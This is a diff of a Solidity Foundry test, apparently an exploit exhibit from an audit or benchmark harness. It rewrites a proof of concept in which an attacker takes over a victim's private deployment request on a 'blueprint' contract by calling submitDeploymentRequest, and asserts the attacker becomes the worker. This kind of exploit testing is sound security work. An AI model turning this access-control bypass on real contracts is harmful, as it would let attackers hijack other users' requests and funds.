@@ -4,34 +4,33 @@ import "./ExhibitHarness.sol";
 
 contract Exploit_108_L03_r1 is ExhibitHarness {
     function exploit() internal override {
-        address victim = address(0xBEEF);
-        address attacker = address(0xCAFE);
-        address privateWorker = address(0x1234);
-
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
         _impact("token_decimals", 18);
 
-        bytes32 pid = bytes32(uint256(0x1234));
+        address victim = vm.addr(0xBEEF);
+        address attacker = vm.addr(0xA11CE);
+        address privateWorker = vm.addr(0xC0FFEE);
+        _attacker(attacker);
+        _victim(victim);
+
+        bytes32 pid = bytes32(uint256(1));
+        string memory proposal = "proposal";
+        string memory url = "http://example.com";
 
         vm.prank(victim);
-        blueprint.createProjectIDAndPrivateDeploymentRequest(
-            pid, "base64Proposal", privateWorker, "serverURL"
+        bytes32 requestID = blueprint.createProjectIDAndPrivateDeploymentRequest(
+            pid, proposal, privateWorker, url
         );
 
-        bytes32 reqId = blueprint.getLatestDeploymentRequestID(victim);
+        (, address worker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(worker, privateWorker, "worker not private worker");
 
-        bytes memory data = abi.encodeWithSignature(
-            "submitDeploymentRequest(bytes32,bytes32)", pid, reqId
+        bytes memory data = abi.encodeWithSelector(
+            blueprint.submitDeploymentRequest.selector, pid, requestID
         );
+        bool ok = _bypass("claimPrivateRequest", address(blueprint), data);
+        assertTrue(ok, "bypass failed");
 
-        vm.prank(attacker);
-        bool ok = _bypass("attackerHijacksPrivateDeploymentRequest", address(blueprint), data);
-        assertTrue(ok, "private deployment request not hijackable");
-
-        (, address worker) = blueprint.requestDeploymentStatus(reqId);
-        assertEq(worker, attacker, "worker not attacker");
+        (, address newWorker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(newWorker, attacker, "attacker not worker");
     }
 }
